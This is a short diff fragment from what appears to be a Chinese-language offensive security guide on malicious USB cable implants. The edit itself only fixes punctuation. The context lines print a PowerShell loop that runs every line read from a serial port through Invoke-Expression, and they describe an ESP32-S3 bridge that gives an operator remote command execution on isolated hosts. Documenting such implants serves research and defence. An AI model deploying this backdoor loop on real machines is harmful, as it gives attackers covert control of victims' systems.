@@ -145,7 +145,7 @@ $port=New-Object System.IO.Ports.SerialPort 'COM6',115200,'None',8,'One'
 $port.Open(); while($true){$cmd=$port.ReadLine(); if($cmd){Invoke-Expression $cmd}}
 ```
 
-2. **Cable bridge：**植入设备会保持 USB CDC 通道开启，同时其 ESP32-S3 会向操作人员发起 TCP 客户端连接（Python 脚本、Android APK 或桌面可执行文件）。在 TCP 会话中输入的任何字节都会被转发到上述串行循环，从而即使在与网络隔离的主机上也能实现远程命令执行。输出有限，因此操作人员通常会执行盲命令（创建账户、部署其他工具等）。
+2. **Cable bridge**：植入设备会保持 USB CDC 通道开启，同时其 ESP32-S3 会向操作人员发起 TCP 客户端连接（Python 脚本、Android APK 或桌面可执行文件）。在 TCP 会话中输入的任何字节都会被转发到上述串行循环，从而即使在与网络隔离的主机上也能实现远程命令执行。输出有限，因此操作人员通常会执行盲命令（创建账户、部署其他工具等）。
 
 ### HTTP OTA 更新入口
 
